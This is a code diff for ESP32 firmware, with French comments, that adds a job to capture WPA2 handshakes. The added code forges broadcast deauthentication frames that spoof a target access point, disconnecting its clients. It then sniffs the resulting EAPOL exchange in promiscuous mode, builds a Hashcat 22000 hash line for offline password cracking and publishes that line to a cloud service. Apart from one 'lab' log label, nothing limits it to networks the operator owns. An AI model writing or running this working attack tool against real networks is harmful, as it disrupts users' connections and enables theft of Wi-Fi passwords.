@@ -2,6 +2,7 @@
 #include <stdint.h>
 #include <string.h>
 #include "esp_log.h"
+#include "esp_attr.h"
 #include "esp_wifi.h"
 #include "esp_event.h"
 #include "esp_netif.h"
@@ -12,6 +13,7 @@
 #include "radio.h"
 #include "jobs.h"
 #include "portal.h"
+#include "cloud.h"
 #include "app_config.h"
 
 // F15 : travaux exécutés par radio_task. Ils ne touchent ni au mode Wi-Fi (fait par l'arbitre)
@@ -211,6 +213,342 @@ static esp_err_t job_deauth(void *arg)
     return ret;
 }
 
+/* ----------------------------- Handshake ------------------------------ */
+
+// Capture d'un handshake WPA2 complet (M1+M2), technique classique d'aircrack-ng : on force un
+// client déjà associé à se reconnecter (rafale de deauth 0xC0 usurpant l'AP, même trame que le
+// travail deauth) puis on écoute en mode promiscuous le 4-way handshake qui en résulte. Seuls M1
+// (ANonce + Replay Counter, depuis l'AP) et M2 (MIC + trame EAPOL complète, depuis le client) sont
+// gardés : la paire est validée par l'égalité des Replay Counters, puis publiée sur ack au format
+// Hashcat 22000 (type 02, WPA*02*). M3/M4 ne servent pas au craquage hors ligne.
+
+struct handshake_arg {
+    uint8_t bssid[6];
+    uint8_t channel;
+    uint8_t ssid_len;
+    uint32_t timeout_s;
+    char ssid[33];
+};
+
+_Static_assert(sizeof(struct handshake_arg) <= RADIO_JOB_ARG_MAX, "paramètres handshake trop grands pour la file");
+
+// Offsets depuis le début de la trame EAPOL (IEEE 802.11-2020 §12.7.2) : version+type+longueur (4 o)
+// puis Descriptor Type(1) + Key Info(2) + Key Length(2) + Replay Counter(8) + Key Nonce(32) + …
+#define HS_EAPOL_LLC_LEN   8       // en-tête LLC/SNAP (AA AA 03 + OUI + ethertype 0x888E)
+#define HS_KEY_DESC_TYPE   0       // 1 octet dans le corps EAPOL-Key (0x02 = RSN/WPA2)
+#define HS_KEY_INFO        1       // 2 octets, poids fort d'abord
+#define HS_KEY_REPLAY      5       // 8 octets (Replay Counter)
+#define HS_KEY_NONCE       13      // 32 octets (ANonce dans M1)
+#define HS_KEY_MIC         77      // 16 octets
+#define HS_KEY_MIN         95      // corps minimal lu (jusqu'à Key Data Length inclus)
+#define HS_REPLAY_LEN      8
+#define HS_NONCE_LEN       32
+#define HS_MIC_LEN         16
+#define HS_KEYINFO_PAIRWISE 0x0008
+#define HS_KEYINFO_INSTALL  0x0040
+#define HS_KEYINFO_ACK      0x0080
+#define HS_KEYINFO_MIC      0x0100
+
+#define HS_FC_TYPE_MASK    0x000C
+#define HS_FC_SUBTYPE_MASK 0x00F0
+#define HS_FC_TODS_MASK    0x0100
+#define HS_FC_FROMDS_MASK  0x0200
+#define HS_FC_TYPE_DATA    0x0008
+#define HS_FC_ORDER_MASK   0x8000
+#define HS_FC_DEAUTH       0x00C0
+#define HS_REASON_CLASS3   7       // même raison que le travail deauth (défaut d'aireplay-ng)
+
+#define HS_HASH_CAP ((size_t)sizeof s_hs_hash)
+
+typedef struct __attribute__((packed)) {
+    uint16_t frame_ctrl;
+    uint16_t duration;
+    uint8_t addr1[6];
+    uint8_t addr2[6];
+    uint8_t addr3[6];
+    uint16_t seq_ctrl;
+} hs_hdr_t;
+
+typedef struct {
+    const uint8_t *eapol;      // début de la trame EAPOL (version, type, longueur, corps)
+    uint16_t len;
+    const uint8_t *sta;        // client, déduit du header 802.11 (jamais l'AP)
+} hs_eapol_t;
+
+// Écrit par le callback promiscuous (tâche Wi-Fi), lu par le travail après l'arrêt de l'écoute.
+static volatile bool s_hs_listen;
+static volatile bool s_hs_m1;
+static volatile bool s_hs_done;
+static uint8_t s_hs_bssid[6];
+static uint8_t s_hs_anonce[HS_NONCE_LEN];
+static uint8_t s_hs_replay[HS_REPLAY_LEN];
+static uint8_t s_hs_sta[6];
+static uint8_t s_hs_mic[HS_MIC_LEN];
+static uint8_t s_hs_eapol[HANDSHAKE_EAPOL_MAX];
+static uint16_t s_hs_eapol_len;
+static char s_hs_hash[HANDSHAKE_HASH_MAX];
+static uint16_t s_hs_seq;
+
+// Isole la trame EAPOL (ethertype 0x888E) d'une trame data 802.11 échangée avec le BSSID ciblé.
+static bool IRAM_ATTR hs_extract(const wifi_promiscuous_pkt_t *pkt, const uint8_t bssid[6], hs_eapol_t *out)
+{
+    uint16_t sig_len = pkt->rx_ctrl.sig_len;
+    if (sig_len < sizeof(hs_hdr_t)) {
+        return false;
+    }
+    const hs_hdr_t *hdr = (const hs_hdr_t *)pkt->payload;
+    uint16_t fc = hdr->frame_ctrl;
+    if ((fc & HS_FC_TYPE_MASK) != HS_FC_TYPE_DATA) {
+        return false;
+    }
+
+    bool to_ds = (fc & HS_FC_TODS_MASK) != 0;
+    bool from_ds = (fc & HS_FC_FROMDS_MASK) != 0;
+    const uint8_t *ap;
+    const uint8_t *sta;
+    if (to_ds && !from_ds) {              // STA -> AP (M2, M4)
+        ap = hdr->addr1;
+        sta = hdr->addr2;
+    } else if (!to_ds && from_ds) {        // AP -> STA (M1, M3)
+        ap = hdr->addr2;
+        sta = hdr->addr1;
+    } else {
+        return false;                     // IBSS/mesh : hors sujet ici
+    }
+    if (memcmp(ap, bssid, 6) != 0) {
+        return false;
+    }
+
+    uint16_t hdr_len = (uint16_t)sizeof(hs_hdr_t);
+    uint8_t subtype = (uint8_t)((fc & HS_FC_SUBTYPE_MASK) >> 4);
+    if (subtype >= 8 && subtype <= 11) {  // QoS Data : en-tête allongé
+        hdr_len += 2;
+        if ((fc & HS_FC_ORDER_MASK) != 0) {
+            hdr_len += 4;
+        }
+    }
+    if (sig_len <= (uint16_t)(hdr_len + HS_EAPOL_LLC_LEN + 4)) {
+        return false;
+    }
+
+    const uint8_t *p = pkt->payload + hdr_len;
+    uint16_t len = (uint16_t)(sig_len - hdr_len);
+    if (p[0] != 0xAA || p[1] != 0xAA || p[2] != 0x03) {
+        return false;
+    }
+    if (p[6] != 0x88 || p[7] != 0x8E) {   // ethertype EAPOL
+        return false;
+    }
+    out->eapol = p + HS_EAPOL_LLC_LEN;
+    out->len = (uint16_t)(len - HS_EAPOL_LLC_LEN);
+    out->sta = sta;
+    return out->len >= 4 && out->eapol[1] == 0x03;     // type EAPOL-Key
+}
+
+// Callback promiscuous : mémorise ANonce + Replay Counter du M1, puis valide et garde le M2
+// (même Replay Counter) d'un vrai client. Aucun log ici (contexte de la tâche Wi-Fi).
+static void IRAM_ATTR hs_rx_cb(void *buf, wifi_promiscuous_pkt_type_t type)
+{
+    if (!s_hs_listen || s_hs_done) {
+        return;
+    }
+    if (type != WIFI_PKT_DATA) {
+        return;
+    }
+
+    hs_eapol_t ef;
+    if (!hs_extract((const wifi_promiscuous_pkt_t *)buf, s_hs_bssid, &ef)) {
+        return;
+    }
+
+    const uint8_t *key = ef.eapol + 4;
+    uint16_t key_len = (uint16_t)(ef.len - 4);
+    if (key_len < HS_KEY_MIN) {
+        return;
+    }
+    if (key[HS_KEY_DESC_TYPE] != 0x02) {
+        return;                           // descripteur RSN/WPA2 uniquement
+    }
+
+    uint16_t info = (uint16_t)(((uint16_t)key[HS_KEY_INFO] << 8) | key[HS_KEY_INFO + 1]);
+    if ((info & HS_KEYINFO_PAIRWISE) == 0) {
+        return;
+    }
+    bool ack = (info & HS_KEYINFO_ACK) != 0;
+    bool mic = (info & HS_KEYINFO_MIC) != 0;
+    bool install = (info & HS_KEYINFO_INSTALL) != 0;
+    bool is_msg1 = ack && !mic && !install;
+    bool is_msg2 = !ack && mic && !install;
+
+    if (is_msg1) {
+        memcpy(s_hs_replay, key + HS_KEY_REPLAY, HS_REPLAY_LEN);
+        memcpy(s_hs_anonce, key + HS_KEY_NONCE, HS_NONCE_LEN);
+        s_hs_m1 = true;
+        return;
+    }
+
+    if (!is_msg2 || !s_hs_m1 || ef.len > HANDSHAKE_EAPOL_MAX) {
+        return;
+    }
+    if (memcmp(key + HS_KEY_REPLAY, s_hs_replay, HS_REPLAY_LEN) != 0) {
+        return;                           // paire M1/M2 incohérente
+    }
+    memcpy(s_hs_sta, ef.sta, 6);
+    memcpy(s_hs_mic, key + HS_KEY_MIC, HS_MIC_LEN);
+    memcpy(s_hs_eapol, ef.eapol, ef.len);
+    memset(s_hs_eapol + 4 + HS_KEY_MIC, 0, HS_MIC_LEN);   // hashcat recalcule le MIC sur ce champ nul
+    s_hs_eapol_len = ef.len;
+    s_hs_done = true;
+}
+
+static void hs_deauth_burst(const uint8_t bssid[6])
+{
+    static const uint8_t bcast[6] = { 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF };
+    uint8_t frame[26];
+    for (int i = 0; i < HANDSHAKE_DEAUTH_BURST; i++) {
+        build_mgmt(frame, HS_FC_DEAUTH, bssid, bcast, s_hs_seq++, HS_REASON_CLASS3);
+        esp_err_t e = esp_wifi_80211_tx(WIFI_IF_STA, frame, (int)sizeof frame, false);
+        if (e != ESP_OK) {
+            ESP_LOGW(TAG, "handshake : deauth non transmis (%s)", esp_err_to_name(e));
+        }
+        if (i + 1 < HANDSHAKE_DEAUTH_BURST) {
+            vTaskDelay(pdMS_TO_TICKS(HANDSHAKE_DEAUTH_MS));
+        }
+    }
+}
+
+static void hs_mac_str(char *out, const uint8_t mac[6])
+{
+    static const char HEX[] = "0123456789abcdef";
+    for (int i = 0; i < 6; i++) {
+        out[i * 3] = HEX[mac[i] >> 4];
+        out[i * 3 + 1] = HEX[mac[i] & 0x0F];
+        out[i * 3 + 2] = (i < 5) ? ':' : '\0';
+    }
+}
+
+static void hs_hash_ch(size_t *pos, char c)
+{
+    if (*pos + 1 < HS_HASH_CAP) {
+        s_hs_hash[*pos] = c;
+        (*pos)++;
+    }
+    s_hs_hash[*pos < HS_HASH_CAP ? *pos : HS_HASH_CAP - 1] = '\0';
+}
+
+static void hs_hash_hex(size_t *pos, const uint8_t *data, size_t len)
+{
+    static const char HEX[] = "0123456789abcdef";
+    for (size_t i = 0; i < len && *pos + 2 < HS_HASH_CAP; i++) {
+        s_hs_hash[*pos] = HEX[data[i] >> 4];
+        (*pos)++;
+        s_hs_hash[*pos] = HEX[data[i] & 0x0F];
+        (*pos)++;
+    }
+    s_hs_hash[*pos < HS_HASH_CAP ? *pos : HS_HASH_CAP - 1] = '\0';
+}
+
+// Ligne Hashcat 22000 type 02 : WPA*02*MIC*BSSID*STA*ESSID*ANONCE*EAPOL*MESSAGEPAIR.
+static void hs_hash_build(const struct handshake_arg *a)
+{
+    static const char PREFIX[] = "WPA*02*";
+    size_t pos = 0;
+    for (size_t i = 0; PREFIX[i] != '\0'; i++) {
+        hs_hash_ch(&pos, PREFIX[i]);
+    }
+    hs_hash_hex(&pos, s_hs_mic, HS_MIC_LEN);
+    hs_hash_ch(&pos, '*');
+    hs_hash_hex(&pos, a->bssid, 6);
+    hs_hash_ch(&pos, '*');
+    hs_hash_hex(&pos, s_hs_sta, 6);
+    hs_hash_ch(&pos, '*');
+    hs_hash_hex(&pos, (const uint8_t *)a->ssid, a->ssid_len);
+    hs_hash_ch(&pos, '*');
+    hs_hash_hex(&pos, s_hs_anonce, HS_NONCE_LEN);
+    hs_hash_ch(&pos, '*');
+    hs_hash_hex(&pos, s_hs_eapol, s_hs_eapol_len);
+    hs_hash_ch(&pos, '*');
+    hs_hash_ch(&pos, '0');                 // message pair 00 : paire M1+M2 fraîche
+    hs_hash_ch(&pos, '0');
+}
+
+static esp_err_t job_handshake(void *arg)
+{
+    const struct handshake_arg *a = (const struct handshake_arg *)arg;
+    esp_err_t e = esp_wifi_set_channel(a->channel, WIFI_SECOND_CHAN_NONE);
+    if (e != ESP_OK) {
+        ESP_LOGE(TAG, "handshake : canal %u refusé (%s)", (unsigned)a->channel, esp_err_to_name(e));
+        return e;
+    }
+
+    memcpy(s_hs_bssid, a->bssid, sizeof s_hs_bssid);
+    s_hs_m1 = false;
+    s_hs_done = false;
+    s_hs_eapol_len = 0;
+
+    wifi_promiscuous_filter_t filt = { .filter_mask = WIFI_PROMIS_FILTER_MASK_DATA };
+    e = esp_wifi_set_promiscuous_filter(&filt);
+    if (e == ESP_OK) {
+        e = esp_wifi_set_promiscuous_rx_cb(hs_rx_cb);
+    }
+    if (e == ESP_OK) {
+        e = esp_wifi_set_promiscuous(true);
+    }
+    if (e != ESP_OK) {
+        ESP_LOGE(TAG, "handshake : écoute promiscuous impossible (%s)", esp_err_to_name(e));
+        esp_wifi_set_promiscuous_rx_cb(NULL);
+        esp_wifi_set_promiscuous(false);
+        return e;
+    }
+    s_hs_listen = true;
+
+    ESP_LOGW(TAG, "handshake (lab) : %02x:%02x:%02x:%02x:%02x:%02x « %.*s » canal %u, %u s",
+             (unsigned)a->bssid[0], (unsigned)a->bssid[1], (unsigned)a->bssid[2],
+             (unsigned)a->bssid[3], (unsigned)a->bssid[4], (unsigned)a->bssid[5],
+             (int)a->ssid_len, a->ssid, (unsigned)a->channel, (unsigned)a->timeout_s);
+    hs_deauth_burst(a->bssid);
+
+    int64_t start = esp_timer_get_time();
+    int64_t last_burst = start;
+    while (!s_hs_done && !radio_should_stop() &&
+           (esp_timer_get_time() - start) < (int64_t)a->timeout_s * 1000000) {
+        vTaskDelay(pdMS_TO_TICKS(HANDSHAKE_POLL_MS));
+        // Tant qu'aucun M1 n'a été vu, on relance une rafale : trames de gestion non ACKées, un
+        // client en veille radio peut manquer la première. Après M1, un nouveau deauth ferait
+        // repartir le handshake de zéro au lieu de laisser arriver M2.
+        if (!s_hs_m1 && (esp_timer_get_time() - last_burst) >= (int64_t)HANDSHAKE_REBURST_MS * 1000) {
+            ESP_LOGI(TAG, "handshake : aucun M1 vu, nouvelle rafale deauth");
+            hs_deauth_burst(a->bssid);
+            last_burst = esp_timer_get_time();
+        }
+        radio_wdt_reset();
+    }
+
+    s_hs_listen = false;
+    esp_wifi_set_promiscuous(false);
+    esp_wifi_set_promiscuous_rx_cb(NULL);
+
+    if (!s_hs_done) {
+        ESP_LOGW(TAG, "handshake : timeout sans paire M1+M2 sur %02x:%02x:%02x:%02x:%02x:%02x",
+                 (unsigned)a->bssid[0], (unsigned)a->bssid[1], (unsigned)a->bssid[2],
+                 (unsigned)a->bssid[3], (unsigned)a->bssid[4], (unsigned)a->bssid[5]);
+        return ESP_ERR_TIMEOUT;
+    }
+
+    hs_hash_build(a);
+    char bssid_str[18];
+    char sta_str[18];
+    hs_mac_str(bssid_str, a->bssid);
+    hs_mac_str(sta_str, s_hs_sta);
+    ESP_LOGW(TAG, "handshake : paire M1+M2 capturée (client %s, %u o EAPOL)", sta_str,
+             (unsigned)s_hs_eapol_len);
+    e = cloud_publish_handshake(bssid_str, a->ssid, sta_str, s_hs_hash);
+    if (e != ESP_OK) {
+        ESP_LOGW(TAG, "handshake : publication du hash impossible (%s)", esp_err_to_name(e));
+    }
+    return e;
+}
+
 /* -------------------------------- STA --------------------------------- */
 
 #define BIT_GOT_IP  (1u << 0)
@@ -352,6 +690,41 @@ esp_err_t job_submit_deauth(const char *bssid, const char *client, uint32_t chan
         .arg = &arg,
         .arg_size = sizeof arg,
         .max_s = dur_s + 2,
+    };
+    return radio_submit(&job);
+}
+
+esp_err_t job_submit_handshake(const char *bssid, const char *ssid, uint32_t channel, uint32_t timeout_s)
+{
+    uint8_t mac[6];
+    if (!parse_mac(bssid, mac)) {
+        return ESP_ERR_INVALID_ARG;
+    }
+    if (ssid == NULL || ssid[0] == '\0' || strlen(ssid) > 32) {
+        return ESP_ERR_INVALID_ARG;
+    }
+    if (channel < WIFI_CHANNEL_MIN || channel > WIFI_CHANNEL_MAX) {
+        return ESP_ERR_INVALID_ARG;
+    }
+    if (timeout_s == 0) {
+        timeout_s = HANDSHAKE_TIMEOUT_S;
+    }
+    if (timeout_s > HANDSHAKE_MAX_S) {
+        timeout_s = HANDSHAKE_MAX_S;
+    }
+    struct handshake_arg arg = { 0 };
+    memcpy(arg.bssid, mac, 6);
+    strlcpy(arg.ssid, ssid, sizeof arg.ssid);
+    arg.ssid_len = (uint8_t)strlen(arg.ssid);
+    arg.channel = (uint8_t)channel;
+    arg.timeout_s = timeout_s;
+    const radio_job_t job = {
+        .name = "handshake",
+        .needs = WIFI_MODE_STA,
+        .run = job_handshake,
+        .arg = &arg,
+        .arg_size = sizeof arg,
+        .max_s = timeout_s + HANDSHAKE_MARGIN_S,
     };
     return radio_submit(&job);
 }
